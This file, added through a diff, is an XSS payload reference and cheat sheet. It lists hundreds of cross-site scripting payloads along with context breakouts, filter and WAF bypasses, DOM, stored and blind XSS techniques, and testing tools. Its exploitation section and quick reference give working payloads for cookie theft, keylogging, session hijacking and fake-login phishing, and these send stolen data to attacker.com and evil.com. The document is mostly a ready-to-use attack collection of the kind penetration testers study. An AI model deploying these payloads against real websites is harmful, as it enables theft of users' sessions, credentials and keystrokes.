@@ -1,0 +1,984 @@
+========================================
+        XSS PAYLOAD REFERENCE
+   Cross-Site Scripting Attack Guide
+========================================
+
+========================================
+      SECTION 1: BASIC PAYLOADS
+========================================
+
+-----------------------------------------
+1.1 STANDARD PROOF OF CONCEPT
+-----------------------------------------
+Classic script tag (most basic):
+    <script>alert(1)</script>
+    <script>alert('XSS')</script>
+    <script>alert(document.domain)</script>
+    <script>alert(document.cookie)</script>
+
+Modern alternatives to alert():
+    <script>confirm(1)</script>
+    <script>prompt(1)</script>
+    <script>print()</script>
+    <script>console.log('XSS')</script>
+
+-----------------------------------------
+1.2 IMAGE TAG VECTORS
+-----------------------------------------
+Image error handler (fires when image fails to load):
+    <img src=x onerror=alert(1)>
+    <img src=x onerror="alert(1)">
+    <img src=x onerror='alert(1)'>
+    <img/src=x onerror=alert(1)>
+    <img src=x onerror=alert`1`>
+
+Image with valid source plus handler:
+    <img src=valid.jpg onload=alert(1)>
+
+-----------------------------------------
+1.3 SVG VECTORS
+-----------------------------------------
+SVG onload (effective in modern browsers):
+    <svg onload=alert(1)>
+    <svg/onload=alert(1)>
+    <svg onload="alert(1)">
+
+SVG with script:
+    <svg><script>alert(1)</script></svg>
+
+SVG animate:
+    <svg><animate onbegin=alert(1) attributeName=x>
+
+SVG set:
+    <svg><set onbegin=alert(1) attributename=x>
+
+-----------------------------------------
+1.4 BODY/DOCUMENT VECTORS
+-----------------------------------------
+Body onload (executes on page load):
+    <body onload=alert(1)>
+    <body onpageshow=alert(1)>
+    <body onfocus=alert(1)>
+    <body onresize=alert(1)>
+
+-----------------------------------------
+1.5 INPUT/FORM VECTORS
+-----------------------------------------
+Autofocus (fires instantly without user action):
+    <input onfocus=alert(1) autofocus>
+    <input onblur=alert(1) autofocus><input autofocus>
+    <textarea onfocus=alert(1) autofocus>
+
+Select element:
+    <select onfocus=alert(1) autofocus>
+    <select autofocus onfocus=alert(1)>
+
+Button:
+    <button onfocus=alert(1) autofocus>
+
+-----------------------------------------
+1.6 MEDIA TAG VECTORS
+-----------------------------------------
+Audio tag:
+    <audio src=x onerror=alert(1)>
+    <audio><source onerror=alert(1)>
+
+Video tag:
+    <video><source onerror=alert(1)>
+    <video src=x onerror=alert(1) poster=x>
+
+-----------------------------------------
+1.7 IFRAME VECTORS
+-----------------------------------------
+JavaScript protocol in iframe:
+    <iframe src="javascript:alert(1)">
+    <iframe src=javascript:alert(1)>
+    <iframe srcdoc="<script>alert(1)</script>">
+
+-----------------------------------------
+1.8 OTHER HTML5 ELEMENTS
+-----------------------------------------
+Details/Summary (triggers when opened):
+    <details open ontoggle=alert(1)>
+    <details ontoggle=alert(1) open>test</details>
+
+Marquee (deprecated but still rendered by most browsers):
+    <marquee onstart=alert(1)>
+    <marquee behavior=alternate onbounce=alert(1)>test</marquee>
+
+Object (LEGACY - javascript: blocked in modern Chrome/Firefox):
+    <object data="javascript:alert(1)">
+
+Embed (LEGACY - javascript: blocked in modern Chrome/Firefox):
+    <embed src="javascript:alert(1)">
+
+Math (LEGACY - xlink:href javascript: blocked in modern browsers):
+    <math><maction actiontype="statusline#http://evil?#" xlink:href="javascript:alert(1)">CLICK</maction></math>
+
+========================================
+    SECTION 2: CONTEXT BREAKOUTS
+========================================
+
+-----------------------------------------
+2.1 BREAKING OUT OF HTML TAGS
+-----------------------------------------
+Escape input tag to inject script:
+    "><script>alert(1)</script>
+    "><img src=x onerror=alert(1)>
+    '><script>alert(1)</script>
+    '><img src=x onerror=alert(1)>
+
+Close and reopen:
+    </tag><script>alert(1)</script>
+    </textarea><script>alert(1)</script>
+    </title><script>alert(1)</script>
+    </style><script>alert(1)</script>
+    </noscript><script>alert(1)</script>
+
+-----------------------------------------
+2.2 BREAKING OUT OF ATTRIBUTES
+-----------------------------------------
+Double quote context:
+    " onmouseover="alert(1)
+    " onfocus="alert(1)" autofocus="
+    " onclick="alert(1)
+    " onload="alert(1)
+    "><script>alert(1)</script>
+
+Single quote context:
+    ' onmouseover='alert(1)
+    ' onfocus='alert(1)' autofocus='
+    ' onclick='alert(1)
+    '><script>alert(1)</script>
+
+No quote context:
+    onmouseover=alert(1)
+    onfocus=alert(1) autofocus
+     onclick=alert(1)
+
+-----------------------------------------
+2.3 BREAKING OUT OF JAVASCRIPT
+-----------------------------------------
+Inside string variable:
+    '-alert(1)-'
+    "-alert(1)-"
+    \'-alert(1)-\'
+    \"-alert(1)-\"
+
+Inside template literal:
+    ${alert(1)}
+    `${alert(1)}`
+
+Break out and execute:
+    </script><script>alert(1)</script>
+    ";alert(1);//
+    ';alert(1);//
+    ";alert(1);var x="
+    ';alert(1);var x='
+
+-----------------------------------------
+2.4 BREAKING OUT OF COMMENTS
+-----------------------------------------
+HTML comment:
+    --><script>alert(1)</script><!--
+    --!><script>alert(1)</script>
+
+JavaScript comment:
+    */alert(1)/*
+    
+    alert(1)//
+
+-----------------------------------------
+2.5 HREF/SRC ATTRIBUTE INJECTION
+-----------------------------------------
+JavaScript protocol (executes in href/src):
+    javascript:alert(1)
+    javascript:alert(document.domain)
+    javascript:alert(document.cookie)
+    javascript://comment%0aalert(1)
+    javascript://https://example.com%0aalert(1)
+
+Data protocol:
+    data:text/html,<script>alert(1)</script>
+    data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+
+    NOTE: data: URIs are blocked for top-level navigation in modern
+    Chrome/Firefox. They still work in <iframe srcdoc> and javascript
+    contexts like eval().
+
+========================================
+     SECTION 3: FILTER BYPASSES
+========================================
+
+-----------------------------------------
+3.1 CASE VARIATION
+-----------------------------------------
+Mixed case (evades case-sensitive filters):
+    <ScRiPt>alert(1)</sCrIpT>
+    <IMG SRC=x oNeRrOr=alert(1)>
+    <sVg OnLoAd=alert(1)>
+    <SCRIPT>alert(1)</SCRIPT>
+
+-----------------------------------------
+3.2 ENCODING BYPASSES
+-----------------------------------------
+URL encoding (for WAF/filter bypass in HTTP requests - server decodes before reflecting):
+    %3Cscript%3Ealert(1)%3C/script%3E
+    %3Csvg%20onload=alert(1)%3E
+
+    NOTE: URL encoding is decoded by the server/browser in URL contexts
+    only. It does NOT work inside HTML attribute values like onerror.
+
+Double URL encoding (when server decodes twice):
+    %253Cscript%253Ealert(1)%253C/script%253E
+
+HTML entity encoding in attribute values (entities ARE decoded in attributes):
+    <img src=x onerror=&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;>
+    <img src=x onerror=&#x61;&#x6c;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;>
+
+    NOTE: &lt;script&gt; does NOT bypass anything - entity-encoded angle
+    brackets render as visible text, not HTML tags. That is the defense,
+    not a bypass.
+
+Decimal HTML entities:
+    <img src=x onerror=&#0000097&#0000108&#0000101&#0000114&#0000116&#0000040&#0000049&#0000041>
+
+Hex HTML entities:
+    <img src=x onerror=&#x61;&#x6C;&#x65;&#x72;&#x74;(1)>
+
+Unicode encoding:
+    <script>\u0061\u006c\u0065\u0072\u0074(1)</script>
+    <script>\u{61}\u{6c}\u{65}\u{72}\u{74}(1)</script>
+
+-----------------------------------------
+3.3 BASE64 ENCODING
+-----------------------------------------
+Base64 payload execution:
+    eval(atob('YWxlcnQoMSk='))
+    
+    Encoding reference:
+    - alert(1)     = YWxlcnQoMSk=
+    - alert('XSS') = YWxlcnQoJ1hTUycp
+    - document.cookie = ZG9jdW1lbnQuY29va2ll
+
+Iframe with base64:
+    <iframe src="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">
+
+-----------------------------------------
+3.4 WHITESPACE BYPASSES
+-----------------------------------------
+Tab character (%09):
+    <svg%09onload=alert(1)>
+    <img%09src=x%09onerror=alert(1)>
+
+Newline (%0a):
+    <svg%0aonload=alert(1)>
+    <script%0a>alert(1)</script>
+
+Carriage return (%0d):
+    <svg%0donload=alert(1)>
+
+Multiple spaces/tabs:
+    <svg     onload=alert(1)>
+    <img src=x    onerror=alert(1)>
+
+Forward slash instead of space:
+    <svg/onload=alert(1)>
+    <img/src=x/onerror=alert(1)>
+
+-----------------------------------------
+3.5 NULL BYTE INJECTION (LEGACY)
+-----------------------------------------
+LEGACY - null bytes do NOT break modern HTML5 parsers.
+Modern browsers replace null bytes with U+FFFD (replacement character).
+These only worked in older IE versions:
+    <scr%00ipt>alert(1)</script>
+    <img src=x onerror=%00alert(1)>
+
+-----------------------------------------
+3.6 TAG MANIPULATION
+-----------------------------------------
+Nested/malformed tags:
+    <<script>alert(1)//
+    <scr<script>ipt>alert(1)</script>
+    <script x>alert(1)</script>
+    <script x="">alert(1)</script>
+
+Extra attributes:
+    <img xxx=x src=x onerror=alert(1)>
+    <img src=x aaa=bbb onerror=alert(1)>
+
+Unclosed tags:
+    <img src=x onerror=alert(1)//
+    <img src=x onerror=alert(1) a="
+    <svg onload=alert(1)//
+
+-----------------------------------------
+3.7 KEYWORD BYPASSES
+-----------------------------------------
+If "script" is filtered:
+    <ScRiPt>alert(1)</ScRiPt>
+    <img src=x onerror=alert(1)>
+    <svg onload=alert(1)>
+    <details open ontoggle=alert(1)>
+
+If "alert" is filtered:
+    confirm(1)
+    prompt(1)
+    console.log(1)
+    eval('al'+'ert(1)')
+    window['al'+'ert'](1)
+    self['al'+'ert'](1)
+    top['al'+'ert'](1)
+    this['al'+'ert'](1)
+    [].constructor.constructor('alert(1)')()
+    Function('alert(1)')()
+
+If "onerror" is filtered:
+    onload=alert(1)
+    onfocus=alert(1) autofocus
+    onmouseover=alert(1)
+    onclick=alert(1)
+
+If parentheses are filtered:
+    alert`1`
+    onerror=alert;throw 1
+    setTimeout`alert\x28document.domain\x29`
+    setInterval`alert\x281\x29`
+
+    NOTE: alert`document.domain` shows the literal string
+    "document.domain" as text, NOT the actual domain value.
+    Tagged template literals pass raw strings, not evaluated
+    expressions. Use onerror=alert;throw 1 for clean PoC.
+
+If quotes are filtered:
+    <script>alert(1)</script>
+    <script>alert(/XSS/)</script>
+    <script>alert(String.fromCharCode(88,83,83))</script>
+    <img src=x onerror=alert(1)>
+
+-----------------------------------------
+3.8 COMMENT INSERTION
+-----------------------------------------
+HTML comments inside tags (LEGACY - does NOT work in modern browsers):
+    <scr<!--comment-->ipt>alert(1)</script>
+    <img src=x on<!---->error=alert(1)>
+
+    NOTE: Modern HTML5 parsers do not allow comments to split tag
+    names or attribute names. These were old IE-era tricks.
+
+JavaScript comments (these DO work):
+    <script>/*comment*/alert(1)</script>
+    <script>alert/*comment*/(1)</script>
+
+-----------------------------------------
+3.9 PROTOCOL BYPASSES
+-----------------------------------------
+If "javascript:" is filtered (HTML entity encoding in href attributes):
+    &#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;:alert(1)
+    &#x6a;&#x61;&#x76;&#x61;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;:alert(1)
+    java&#x09;script:alert(1)
+    java&#x0a;script:alert(1)
+    java&#x0d;script:alert(1)
+
+    NOTE: \u006a (JavaScript Unicode escapes) do NOT work in HTML
+    attribute values - they only work inside JavaScript code.
+
+Alternative protocols:
+    data:text/html,<script>alert(1)</script>
+    data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+
+========================================
+      SECTION 4: DOM-BASED XSS
+========================================
+
+-----------------------------------------
+4.1 DOM XSS SOURCES
+-----------------------------------------
+Common sources (user-controlled input):
+    document.URL
+    document.documentURI
+    document.location
+    document.referrer
+    window.location
+    window.name
+    location.href
+    location.search
+    location.hash
+    history.pushState()
+    history.replaceState()
+
+-----------------------------------------
+4.2 DOM XSS SINKS
+-----------------------------------------
+Dangerous sinks (execute JavaScript):
+    eval()
+    setTimeout()
+    setInterval()
+    Function()
+    
+DOM manipulation sinks:
+    document.write()
+    document.writeln()
+    element.innerHTML
+    element.outerHTML
+    element.insertAdjacentHTML()
+    
+Location sinks:
+    location.href
+    location.assign()
+    location.replace()
+    
+jQuery sinks:
+    $(selector)               (when passed HTML strings)
+    $(selector).html()        (sets inner HTML)
+    $(selector).append()      (appends HTML content)
+    $(selector).prepend()     (prepends HTML content)
+
+-----------------------------------------
+4.3 DOM XSS PAYLOADS
+-----------------------------------------
+Hash-based:
+    http://example.com/page#<script>alert(1)</script>
+    http://example.com/page#<img src=x onerror=alert(1)>
+
+URL parameter:
+    http://example.com/page?input=<script>alert(1)</script>
+
+Document.write exploitation:
+    <script>document.write('<img src=x onerror=alert(1)>')</script>
+
+innerHTML exploitation:
+    <img src=x onerror=alert(1)>
+    <svg onload=alert(1)>
+
+Location-based:
+    javascript:alert(1)
+    data:text/html,<script>alert(1)</script>
+
+-----------------------------------------
+4.4 TESTING FOR DOM XSS
+-----------------------------------------
+Step 1: Find sources
+    Search for: location, document.URL, document.referrer, window.name
+
+Step 2: Trace to sinks
+    Follow how user input reaches dangerous functions
+
+Step 3: Test payloads
+    Inject in URL hash: #<script>alert(1)</script>
+    Inject in URL param: ?x=<script>alert(1)</script>
+
+Step 4: Use browser DevTools
+    Set breakpoints on sink functions
+    Monitor DOM changes
+
+========================================
+     SECTION 5: STORED XSS
+========================================
+
+-----------------------------------------
+5.1 COMMON INJECTION POINTS
+-----------------------------------------
+User profiles:
+    - Username
+    - Display name
+    - Bio/About me
+    - Avatar URL
+    - Website URL
+    - Social media links
+
+Comments/Posts:
+    - Comment body
+    - Post content
+    - Titles/Subjects
+    - Rich text editors
+
+Messages:
+    - Direct messages
+    - Chat messages
+    - Email bodies
+
+Other:
+    - File names (during upload)
+    - Form fields saved to database
+    - Search history
+    - Log entries
+
+-----------------------------------------
+5.2 PERSISTENCE TESTING
+-----------------------------------------
+Step 1: Inject into storage field
+    Add XSS payload to profile, comment, etc.
+
+Step 2: Submit and navigate away
+
+Step 3: Return to view stored content
+
+Step 4: Check if payload executes
+
+Step 5: Test in different contexts (other users viewing)
+
+========================================
+     SECTION 6: REFLECTED XSS
+========================================
+
+-----------------------------------------
+6.1 COMMON INJECTION POINTS
+-----------------------------------------
+URL parameters:
+    ?search=<script>alert(1)</script>
+    ?name=<script>alert(1)</script>
+    ?q=<script>alert(1)</script>
+
+Error messages:
+    - 404 pages reflecting URL
+    - Search results showing query
+    - Error messages showing input
+
+Form reflection:
+    - Input reflected back on same page
+    - Confirmation pages
+
+-----------------------------------------
+6.2 TESTING REFLECTED XSS
+-----------------------------------------
+Step 1: Find reflection points
+    Enter unique string: xyz123test
+    Search response for reflection
+
+Step 2: Determine context
+    - Inside HTML tag?
+    - Inside attribute?
+    - Inside JavaScript?
+    - Inside URL?
+
+Step 3: Craft context-appropriate payload
+
+Step 4: Test for filtering/encoding
+
+Step 5: Bypass filters if needed
+
+========================================
+      SECTION 7: ADVANCED TECHNIQUES
+========================================
+
+-----------------------------------------
+7.1 POLYGLOT PAYLOADS
+-----------------------------------------
+Works in multiple contexts:
+    jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcLiCk=alert() )//
+    
+    ';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//--></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>
+
+Multi-context:
+    '">><marquee><img src=x onerror=confirm(1)></marquee></textarea></title></style></script>
+
+-----------------------------------------
+7.2 SVG FILE XSS
+-----------------------------------------
+Malicious SVG file content:
+    <?xml version="1.0" standalone="no"?>
+    <svg xmlns="http://www.w3.org/2000/svg">
+    <script>alert(1)</script>
+    </svg>
+
+SVG with event handler:
+    <svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)">
+    </svg>
+
+    NOTE: javascript: URIs in SVG <image> href are blocked in
+    modern Chrome/Firefox.
+
+-----------------------------------------
+7.3 PDF XSS (JavaScript in PDFs)
+-----------------------------------------
+Malicious PDF:
+    %PDF-1.4
+    1 0 obj<</Type/Catalog/Pages 2 0 R/OpenAction[3 0 R/O/JavaScript/JS(app.alert('XSS'))]>>
+
+-----------------------------------------
+7.4 MUTATION XSS (mXSS)
+-----------------------------------------
+Exploits browser HTML parsing quirks:
+    <noscript><p title="</noscript><img src=x onerror=alert(1)>">
+    <listing>&lt;img src=x onerror=alert(1)&gt;</listing>
+
+DOMPurify bypass attempts:
+    <math><mtext><table><mglyph><style><img>
+
+-----------------------------------------
+7.5 TEMPLATE INJECTION TO XSS
+-----------------------------------------
+AngularJS 1.6+ (sandbox removed - direct execution):
+    {{constructor.constructor('alert(1)')()}}
+
+AngularJS < 1.6 (sandbox escapes - version-specific):
+    {{$on.constructor('alert(1)')()}}
+
+    NOTE: AngularJS removed the expression sandbox in 1.6 because
+    it was never a security boundary. In < 1.6, the sandbox blocked
+    direct constructor access, so version-specific escape payloads
+    were needed. Check PortSwigger's cheat sheet for per-version escapes.
+
+Vue.js (v2 only - _c is a Vue 2 internal):
+    {{_c.constructor('alert(1)')()}}
+
+    NOTE: Vue 3 uses a different internal API. Modern Vue apps
+    sandbox template expressions, limiting this technique.
+
+Client-side template injection:
+    ${alert(1)}                 (JavaScript template literals)
+
+Server-side template injection (NOT client-side XSS):
+    #{alert(1)}                 (Pug/Jade - server-side)
+    <%= alert(1) %>             (ERB/EJS - server-side)
+
+-----------------------------------------
+7.6 BLIND XSS
+-----------------------------------------
+For testing blind XSS (payload executes elsewhere):
+    <script src="https://yourdomain.com/blind.js"></script>
+    <img src=x onerror="(new Image).src='https://yourdomain.com/collect?c='+document.cookie">
+    
+Use tools:
+    - XSS Hunter Express (self-hosted):
+      https://github.com/mandatoryprogrammer/xsshunter-express
+      (Original xsshunter.com service was sunset)
+    - Burp Collaborator
+    - Your own server logging requests
+
+Inject in:
+    - Contact forms
+    - Support tickets
+    - User-Agent header
+    - Referer header
+    - Log entries
+
+========================================
+    SECTION 8: EVENT HANDLERS
+========================================
+
+-----------------------------------------
+8.1 FULL EVENT HANDLER LIST
+-----------------------------------------
+Mouse events:
+    onclick
+    ondblclick
+    onmousedown
+    onmouseup
+    onmouseover
+    onmouseout
+    onmousemove
+    onmouseenter
+    onmouseleave
+    oncontextmenu
+
+Keyboard events:
+    onkeydown
+    onkeyup
+    onkeypress    (deprecated - use onkeydown instead)
+
+Focus events:
+    onfocus
+    onblur
+    onfocusin
+    onfocusout
+
+Form events:
+    onsubmit
+    onreset
+    onchange
+    oninput
+    oninvalid
+    onselect
+
+Clipboard events:
+    oncopy
+    oncut
+    onpaste
+
+Load events:
+    onload
+    onerror
+    onabort
+    onunload
+    onbeforeunload
+    onpageshow
+    onpagehide
+
+Media events:
+    onplay
+    onpause
+    onended
+    ontimeupdate
+    onvolumechange
+    onseeked
+    onseeking
+    oncanplay
+    ondurationchange
+    onloadeddata
+    onloadedmetadata
+    onprogress
+    onstalled
+    onsuspend
+    onwaiting
+
+Drag events:
+    ondrag
+    ondragstart
+    ondragend
+    ondragenter
+    ondragleave
+    ondragover
+    ondrop
+
+Touch events:
+    ontouchstart
+    ontouchend
+    ontouchmove
+    ontouchcancel
+
+Animation events:
+    onanimationstart
+    onanimationend
+    onanimationiteration
+
+Transition events:
+    ontransitionend
+    ontransitionstart
+    ontransitioncancel
+    ontransitionrun
+
+Other events:
+    onscroll
+    onresize
+    onhashchange
+    onpopstate
+    onstorage
+    onmessage
+    ononline
+    onoffline
+    ontoggle
+    onwheel
+    onsearch        (non-standard, Chrome only)
+    onbegin (SVG)
+    onend (SVG)
+    onrepeat (SVG)
+
+========================================
+      SECTION 9: TESTING WORKFLOW
+========================================
+
+-----------------------------------------
+9.1 XSS TESTING METHODOLOGY
+-----------------------------------------
+STEP 1: IDENTIFY INPUT POINTS
+    - URL parameters
+    - Form fields
+    - Headers (User-Agent, Referer, Cookie)
+    - JSON/XML inputs
+    - File uploads
+    - WebSocket messages
+
+STEP 2: TEST FOR REFLECTION
+    - Inject unique string: abc123xyz
+    - Search response for reflection
+    - Note context of reflection
+
+STEP 3: DETERMINE CONTEXT
+    a) HTML context
+       <div>USER_INPUT</div>
+       Try: <script>alert(1)</script>
+    
+    b) Attribute context
+       <input value="USER_INPUT">
+       Try: " onmouseover="alert(1)
+    
+    c) JavaScript string
+       var x = "USER_INPUT";
+       Try: "-alert(1)-"
+    
+    d) URL context
+       <a href="USER_INPUT">
+       Try: javascript:alert(1)
+
+STEP 4: IDENTIFY FILTERS
+    - Test which characters are blocked
+    - Test which keywords are blocked
+    - Test encoding acceptance
+
+STEP 5: CRAFT BYPASS
+    - Use alternative tags/events
+    - Use encoding
+    - Use polyglots
+
+STEP 6: VERIFY EXECUTION
+    - Check browser console
+    - Confirm payload fires
+
+-----------------------------------------
+9.2 CHARACTER TESTING
+-----------------------------------------
+Test these characters individually:
+    <  >  "  '  /  \  `  (  )  ;  {  }  [  ]  =  +  -  *  %  &  |  !  ?  :  @  #  $  ^  ~
+
+Encode test string:
+    <>"'`;)(&%
+
+-----------------------------------------
+9.3 QUICK FILTER DETECTION
+-----------------------------------------
+Test basic payload:
+    <script>alert(1)</script>
+
+If blocked, test components:
+    <script>    - Is "script" blocked?
+    < >         - Are angle brackets blocked?
+    alert       - Is "alert" blocked?
+    ( )         - Are parentheses blocked?
+
+Test alternatives:
+    <img>       - Are other tags allowed?
+    <svg>       - SVG allowed?
+    onerror     - Event handlers blocked?
+
+-----------------------------------------
+9.4 AUTOMATED TESTING INTEGRATION
+-----------------------------------------
+Burp Suite Intruder:
+    1. Capture request with potential XSS point
+    2. Send to Intruder
+    3. Mark injection point
+    4. Load XSS payload list
+    5. Analyze responses
+
+OWASP ZAP:
+    1. Spider the application
+    2. Run Active Scan with XSS policy
+    3. Review alerts
+
+XSStrike:
+    python xsstrike.py -u "http://target.com/?param=test"
+
+Dalfox:
+    dalfox url "http://target.com/?param=test"
+
+========================================
+       SECTION 10: EXPLOITATION
+========================================
+
+-----------------------------------------
+10.1 COOKIE STEALING
+-----------------------------------------
+Basic cookie exfiltration:
+    <script>new Image().src="http://attacker.com/steal?c="+document.cookie;</script>
+    
+    <script>fetch('http://attacker.com/steal?c='+document.cookie)</script>
+    
+    <img src=x onerror="this.src='http://attacker.com/steal?c='+document.cookie">
+
+    NOTE: Cookies set with the HttpOnly flag are NOT accessible
+    via document.cookie. Only non-HttpOnly cookies can be stolen.
+
+Via redirect:
+    <script>document.location='http://attacker.com/steal?c='+document.cookie</script>
+
+-----------------------------------------
+10.2 KEYLOGGING
+-----------------------------------------
+Basic keylogger:
+    <script>
+    document.onkeypress=function(e){
+    new Image().src="http://attacker.com/log?k="+e.key;
+    }
+    </script>
+
+-----------------------------------------
+10.3 SESSION HIJACKING
+-----------------------------------------
+Steal session and redirect:
+    <script>
+    var c=document.cookie;
+    window.location="http://attacker.com/hijack?cookie="+encodeURIComponent(c);
+    </script>
+
+-----------------------------------------
+10.4 PHISHING VIA XSS
+-----------------------------------------
+Inject fake login form:
+    <script>
+    document.body.innerHTML='<form action="http://attacker.com/phish" method="POST">
+    <input name="user" placeholder="Username">
+    <input name="pass" type="password" placeholder="Password">
+    <input type="submit" value="Login">
+    </form>';
+    </script>
+
+-----------------------------------------
+10.5 DEFACEMENT
+-----------------------------------------
+Replace page content:
+    <script>document.body.innerHTML='<h1>Hacked</h1>';</script>
+
+-----------------------------------------
+10.6 WORM PROPAGATION
+-----------------------------------------
+Self-propagating XSS (like Samy worm):
+    Payload injects itself into other users' profiles
+    Requires stored XSS + ability to post to others
+
+========================================
+        QUICK REFERENCE CHEAT SHEET
+========================================
+
+BASIC PAYLOADS:
+    <script>alert(1)</script>
+    <img src=x onerror=alert(1)>
+    <svg onload=alert(1)>
+    <body onload=alert(1)>
+
+ATTRIBUTE BREAKOUT:
+    " onmouseover="alert(1)
+    ' onclick='alert(1)
+    "><script>alert(1)</script>
+
+JAVASCRIPT BREAKOUT:
+    '-alert(1)-'
+    ";alert(1);//
+    </script><script>alert(1)</script>
+
+FILTER BYPASSES:
+    <ScRiPt>alert(1)</sCrIpT>           (Case)
+    <svg/onload=alert(1)>               (Slash)
+    <img src=x onerror=alert`1`>        (Backticks)
+    eval(atob('YWxlcnQoMSk='))          (Base64)
+    window['al'+'ert'](1)               (String concat)
+
+EVENT HANDLERS (most useful):
+    onerror    onload    onfocus
+    onclick    onmouseover    autofocus
+
+STEAL COOKIES:
+    <script>new Image().src="http://evil.com/?"+document.cookie</script>
+
+========================================
+             RESOURCES
+========================================
+
+Payload Lists:
+    https://github.com/payloadbox/xss-payload-list
+    https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XSS%20Injection
+
+XSS Cheat Sheets:
+    https://portswigger.net/web-security/cross-site-scripting/cheat-sheet
+    https://cheatsheetseries.owasp.org/cheatsheets/XSS_Filter_Evasion_Cheat_Sheet.html
+
+Testing Tools:
+    XSStrike: https://github.com/s0md3v/XSStrike
+    Dalfox: https://github.com/hahwul/dalfox
+    XSS Hunter Express: https://github.com/mandatoryprogrammer/xsshunter-express
+
+Learning:
+    PortSwigger Web Security Academy - XSS Labs
+    HackTheBox/TryHackMe XSS challenges
